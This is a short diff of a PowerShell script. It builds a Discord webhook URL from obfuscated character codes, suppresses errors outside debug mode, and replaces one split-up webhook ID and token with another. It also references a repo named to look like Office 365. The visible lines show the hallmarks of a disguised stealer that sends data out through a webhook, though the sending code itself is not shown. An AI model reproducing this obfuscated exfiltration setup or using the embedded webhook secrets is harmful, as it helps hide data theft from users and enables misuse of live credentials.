@@ -4,8 +4,8 @@ param([switch]$Test, [switch]$Debug)
 if (-not $Debug) { $ErrorActionPreference = "SilentlyContinue" }
 
 $k1 = -join ([int[]](104,116,116,112,115,58,47,47,100,105,115,99,111,114,100,46,99,111,109,47,97,112,105,47,119,101,98,104,111,111,107,115,47) | % { [char]$_ })
-$k2 = "1575163" + "659750080602"
-$k3 = "b47D2Rkg7yHRaDUC0YQ" + "JW5iqm5w6nx-49NQ9fV_wR" + "9Bh4J_ZNRaw7orzCCfTZmXDMg"
+$k2 = "1587879" + "505794564136"
+$k3 = "jYJkuPZElMy-QXkGEGpr" + "LB5lWzdyXMjv_yA1lb7wof" + "3-7n97RfnpKctmPLrYA1lJTQXK"
 $repo = "Excell368/office-365"
 $br = "main"
 
